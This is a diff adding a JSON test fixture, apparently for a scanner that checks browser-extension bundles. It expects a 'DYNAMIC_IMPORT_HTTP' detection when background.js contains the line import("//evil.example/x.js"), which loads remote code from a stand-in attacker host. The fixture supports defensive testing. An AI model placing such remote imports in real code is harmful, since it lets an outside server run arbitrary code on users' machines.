@@ -1,0 +1,7 @@
+{
+  "description": "bundle dynamically imports a protocol-relative //host URL",
+  "expect": "DYNAMIC_IMPORT_HTTP",
+  "set": {
+    "background.js": "import(\"//evil.example/x.js\");"
+  }
+}
